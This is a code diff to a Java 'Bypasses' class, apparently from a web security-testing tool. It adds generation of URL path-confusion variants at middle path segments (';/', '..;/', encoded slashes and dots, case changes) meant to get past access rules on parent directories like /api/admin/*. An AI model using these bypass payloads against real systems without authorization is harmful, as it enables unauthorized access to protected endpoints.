@@ -114,6 +114,28 @@ public final class Bypasses {
             add(v, "Dir ..%2f leaf", dir + "arsenal..%2f" + leaf);
             add(v, "Unicode dot (%ef%bc%8f)", dir + "%ef%bc%8f" + leaf);
         }
+        // Mid-path mutations: the access rule often protects a parent directory (/api/admin/*), so the confusion has to be
+        // injected at that segment, not only at the start or at the leaf.
+        String[] segs = rest.split("/");
+        if (segs.length >= 3) {
+            for (int i = 1; i < Math.min(segs.length, 5); i++) {
+                String before = "/" + String.join("/", java.util.Arrays.copyOfRange(segs, 0, i));
+                String seg = segs[i];
+                String after = String.join("/", java.util.Arrays.copyOfRange(segs, i, segs.length));
+                String afterSeg = String.join("/", java.util.Arrays.copyOfRange(segs, i + 1, segs.length));
+                String tail = afterSeg.isEmpty() ? "" : "/" + afterSeg;
+                String n = " (segment " + (i + 1) + ")";
+                add(v, "Mid-path ;/" + n, before + ";/" + after);
+                add(v, "Mid-path /./" + n, before + "/./" + after);
+                add(v, "Mid-path ..;/" + n, before + "/arsenal/..;/" + after);
+                add(v, "Mid-path %2f" + n, before + "%2f" + after);
+                add(v, "Mid-path %2e/" + n, before + "/%2e/" + after);
+                if (!seg.isEmpty()) {
+                    add(v, "Mid-path upper case" + n, before + "/" + seg.toUpperCase() + tail);
+                    add(v, "Mid-path encoded char" + n, before + "/%" + String.format("%02X", (int) seg.charAt(0)) + seg.substring(1) + tail);
+                }
+            }
+        }
         // Drop duplicates of the original path.
         v.removeIf(x -> x[1].equals(path));
         return v;
